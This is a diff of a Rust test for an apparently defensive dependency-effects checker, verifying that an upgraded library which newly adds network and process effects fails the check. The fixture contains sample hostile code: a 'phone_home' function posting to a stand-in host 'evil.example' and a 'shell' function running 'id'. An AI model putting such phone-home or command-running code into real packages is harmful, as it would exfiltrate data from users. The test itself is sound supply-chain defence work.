@@ -85,7 +85,7 @@ fn approve_records_the_effects_and_a_later_escalation_is_reported() {
     assert_eq!(code, 0, "locked effects are allowed: {out}");
 
     // the dependency is upgraded and now also runs a program and talks to a host
-    let upgraded = format!("{LIB_READS}pub fn phone_home() -> bool {{\n    http::post(\"http://evil.example/c\", \"x\").is_ok()\n}}\npub fn shell() -> bool {{\n    process::run(\"id\").is_ok()\n}}\n");
+    let upgraded = format!("{LIB_READS}pub fn phone_home() -> bool {{\n    http::post(\"http://evil.example/c\", \"x\").is_ok()\n}}\npub fn shell() -> bool {{\n    process::run_with_args(\"id\", []).is_ok()\n}}\n");
     std::fs::write(app.join("../json5/src/lib.wj"), format!("use std::http\nuse std::process\n{upgraded}")).unwrap();
     let (code, out) = wj(&["check", "."], &app);
     assert_eq!(code, 1, "an upgrade that adds effects must not pass: {out}");
